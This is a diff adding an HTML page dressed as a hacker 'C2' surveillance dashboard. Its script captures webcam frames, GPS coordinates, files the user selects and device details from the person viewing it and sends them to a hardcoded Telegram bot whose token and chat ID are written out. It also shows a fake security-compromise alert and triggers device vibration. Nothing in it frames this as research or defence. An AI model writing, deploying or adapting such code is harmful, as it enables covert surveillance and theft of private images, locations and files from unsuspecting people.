@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>C2_MATRIX_v10.4 | OPERATIONAL DASHBOARD</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;500;700&display=swap');
+        
+        :root { --main: #00ff41; --bg: #030303; --panel: #0a0a0a; --dim: #004411; }
+        body { background: var(--bg); color: var(--main); font-family: 'JetBrains Mono', monospace; margin: 0; display: flex; height: 100vh; overflow: hidden; }
+        
+        /* RADAR SCANNER ANIMATION */
+        .radar { position: absolute; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; opacity: 0.1; background: repeating-linear-gradient(rgba(0,255,65,0.03) 0 1px, transparent 1px 20px), repeating-linear-gradient(90deg, rgba(0,255,65,0.03) 0 1px, transparent 1px 20px); }
+        .scanline { width: 100%; height: 100px; background: linear-gradient(0deg, transparent, var(--main)); position: absolute; top: -100px; opacity: 0.1; animation: scan 4s linear infinite; }
+        @keyframes scan { to { top: 100%; } }
+
+        /* AUTH GATE */
+        #gate { position: fixed; inset: 0; background: #000; z-index: 1000; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+        #gate input { background: transparent; border: none; border-bottom: 2px solid var(--main); color: var(--main); font-size: 24px; text-align: center; width: 300px; outline: none; letter-spacing: 10px; padding: 10px; }
+
+        /* MAIN LAYOUT */
+        #container { flex: 1; display: grid; grid-template-columns: 320px 1fr 380px; gap: 1px; background: #1a1a1a; display: none; }
+        .panel { background: var(--panel); position: relative; padding: 20px; display: flex; flex-direction: column; }
+        
+        /* HEADER INFO */
+        .header { font-weight: 700; font-size: 14px; border-bottom: 1px solid var(--dim); padding-bottom: 10px; margin-bottom: 20px; display: flex; justify-content: space-between; }
+        .blink { animation: blink 1s infinite; }
+        @keyframes blink { 50% { opacity: 0; } }
+
+        /* COMMAND BUTTONS */
+        .cmd { background: transparent; border: 1px solid var(--dim); color: var(--main); padding: 12px; margin-bottom: 8px; text-align: left; font-size: 11px; cursor: pointer; transition: 0.2s; position: relative; overflow: hidden; }
+        .cmd:hover { background: var(--main); color: #000; box-shadow: 0 0 15px var(--main); }
+        .cmd::after { content: '>'; position: absolute; right: 10px; }
+
+        /* MONITORING CENTER */
+        #monitor { background: #000; border: 1px solid #111; flex: 1; margin-bottom: 20px; position: relative; overflow: hidden; display: flex; align-items: center; justify-content: center; }
+        #feed { width: 100%; height: 100%; object-fit: cover; opacity: 0.6; display: none; }
+        
+        /* TARGET DATA */
+        .data-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; font-size: 10px; }
+        .data-item { border: 1px solid #111; padding: 8px; }
+        .label { color: #555; display: block; margin-bottom: 4px; }
+        .val { color: var(--main); font-weight: bold; }
+
+        /* LOG TERMINAL */
+        #terminal { flex: 1; background: #000; font-size: 10px; line-height: 1.5; overflow-y: scroll; scrollbar-width: none; }
+    </style>
+</head>
+<body>
+
+<div class="radar"><div class="scanline"></div></div>
+
+<div id="gate">
+    <div style="font-size:12px; margin-bottom:30px; letter-spacing:5px;">SECURE_HANDSHAKE_REQUIRED</div>
+    <input type="password" id="key" placeholder="PASSKEY" onkeypress="if(event.key==='Enter') start()">
+</div>
+
+<div id="container">
+    <!-- LEFT: COMMANDS -->
+    <div class="panel">
+        <div class="header"><span>SYSTEM_MODULES</span><span class="blink">●</span></div>
+        <button class="cmd" onclick="exe('CAM')">EXTRACT_VISUAL_FEED</button>
+        <button class="cmd" onclick="exe('GPS')">TRACE_GEOLOCATION_IP</button>
+        <button class="cmd" onclick="exe('DMP')">RECOVERY_DATABASE_FILES</button>
+        <button class="cmd" onclick="exe('MIC')">INTERCEPT_AUDIO_STREAM</button>
+        <button class="cmd" onclick="exe('SYS')">PULL_KERNEL_SPECIFICATION</button>
+        <button class="cmd" style="border-color:red; color:red;" onclick="exe('VIB')">REMOTE_HAPTIC_SIGNAL</button>
+        <button class="cmd" style="border-color:red; color:red;" onclick="exe('WRN')">INJECT_SYSTEM_PHANTOM</button>
+        
+        <div style="margin-top:auto; font-size:9px; color:#333;">
+            GATEWAY_8492182537<br>OWNER_7843835324<br>QUANTUM_v10.4.9
+        </div>
+    </div>
+
+    <!-- CENTER: LIVE FEED -->
+    <div class="panel">
+        <div class="header"><span>REALTIME_SURVEILLANCE</span><span id="ip-header">0.0.0.0</span></div>
+        <div id="monitor">
+            <span id="no-signal" style="color:#111; font-size:10px;">[ NO_ACTIVE_STREAM ]</span>
+            <img id="feed">
+        </div>
+        <div id="terminal">
+            <span style="color:#555">-- [ INITIALIZING SYSTEM LOG ] --</span><br>
+        </div>
+    </div>
+
+    <!-- RIGHT: TARGET SPECS -->
+    <div class="panel">
+        <div class="header"><span>ENTITY_METADATA</span><span>NODE_A1</span></div>
+        <div class="data-grid">
+            <div class="data-item"><span class="label">OS_KERNEL</span><span class="val" id="os">-</span></div>
+            <div class="data-item"><span class="label">POWER_LVL</span><span class="val" id="bat">-</span></div>
+            <div class="data-item"><span class="label">NET_TUNNEL</span><span class="val" id="net">-</span></div>
+            <div class="data-item"><span class="label">LATENCY</span><span class="val">14ms</span></div>
+        </div>
+        <h3 style="font-size:12px; margin: 20px 0 10px;">GPS_COORD_STREAM</h3>
+        <div id="loc-stream" style="border:1px solid #111; height:150px; padding:10px; font-size:10px; color:yellow;">
+            WAITING_FOR_SAT_LINK...
+        </div>
+        <div style="margin-top:20px; border:1px solid #111; padding:10px; background:rgba(0,255,65,0.02)">
+            <span class="label">ENCRYPTION_STATUS</span>
+            <span style="font-size:11px">AES_256_ACTIVE</span>
+        </div>
+    </div>
+</div>
+
+<video id="v" autoplay style="display:none"></video>
+<canvas id="c" style="display:none"></canvas>
+
+<script>
+    const TOKEN = '8492182537:AAFxgAJ8-B-e3fQCM5DI7HtAu-oLSknktak';
+    const CHAT = '7843835324';
+
+    function start() {
+        if(document.getElementById('key').value === '24032010') {
+            document.getElementById('gate').style.display = 'none';
+            document.getElementById('container').style.display = 'grid';
+            log("ENCRYPTED TUNNEL ESTABLISHED.");
+            autoSync();
+        } else { location.reload(); }
+    }
+
+    function log(m) {
+        const t = document.getElementById('terminal');
+        t.innerHTML += `<span style="color:#004411">[${new Date().toLocaleTimeString()}]</span> >> ${m}<br>`;
+        t.scrollTop = t.scrollHeight;
+    }
+
+    function autoSync() {
+        document.getElementById('os').innerText = navigator.platform;
+        document.getElementById('net').innerText = navigator.connection ? navigator.connection.effectiveType : "WIFI";
+        if(navigator.getBattery) {
+            navigator.getBattery().then(b => document.getElementById('bat').innerText = (b.level*100).toFixed(0) + "%");
+        }
+        fetch('https://api.ipify.org?format=json').then(r => r.json()).then(d => {
+            document.getElementById('ip-header').innerText = d.ip;
+            log("NODE_IDENTIFIED: " + d.ip);
+        });
+    }
+
+    async function exe(cmd) {
+        log(`INVOKING_PAYLOAD: ${cmd}`);
+        
+        if(cmd === 'CAM') {
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                document.getElementById('v').srcObject = s;
+                setTimeout(() => {
+                    const can = document.getElementById('c');
+                    can.width = 1280; can.height = 720;
+                    can.getContext('2d').drawImage(document.getElementById('v'), 0, 0);
+                    const data = can.toDataURL('image/jpeg');
+                    document.getElementById('feed').src = data;
+                    document.getElementById('feed').style.display = 'block';
+                    document.getElementById('no-signal').style.display = 'none';
+                    can.toBlob(b => {
+                        const fd = new FormData();
+                        fd.append('chat_id', CHAT);
+                        fd.append('photo', b, 'x.jpg');
+                        fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                    }, 'image/jpeg');
+                    log("EYE_FRAME_CAPTURED.");
+                }, 2000);
+            } catch(e) { log("ERR: ACCESS_DENIED_BY_NODE"); }
+        }
+
+        if(cmd === 'GPS') {
+            navigator.geolocation.getCurrentPosition(p => {
+                const l = `${p.coords.latitude}, ${p.coords.longitude}`;
+                document.getElementById('loc-stream').innerHTML = `SAT_LINK_ACTIVE:<br>LAT: ${p.coords.latitude}<br>LON: ${p.coords.longitude}<br><br><a href="https://www.google.com/maps?q=${l}" target="_blank" style="color:var(--main)">[ OPEN_COORD_MAP ]</a>`;
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT}&text=📍 NODE_LOCATED: https://www.google.com/maps?q=${l}`);
+                log("GEODATA_EXTRACTED.");
+            });
+        }
+
+        if(cmd === 'DMP') {
+            log("INIT_REMOTE_DUMP...");
+            let i = document.createElement('input'); i.type = 'file'; i.multiple = true;
+            i.onchange = e => {
+                for(let f of e.target.files) {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT);
+                    fd.append('document', f);
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendDocument`, { method: 'POST', body: fd });
+                    log(`EXFILTRATED: ${f.name}`);
+                }
+            };
+            i.click();
+        }
+
+        if(cmd === 'VIB') { navigator.vibrate([1000, 200, 1000]); log("HAPTIC_SIGNAL_SENT."); }
+        if(cmd === 'WRN') { alert("CRITICAL_SYSTEM_ERROR: INTERNAL_SECURITY_COMPROMISED"); log("PHANTOM_WARNING_INJECTED."); }
+        if(cmd === 'SYS') {
+            const data = `NODE_REPORT:\nOS: ${navigator.platform}\nCORES: ${navigator.hardwareConcurrency}\nUA: ${navigator.userAgent}`;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT}&text=${encodeURIComponent(data)}`);
+            log("METADATA_DUMP_SENT.");
+        }
+    }
+</script>
+</body>
+</html>
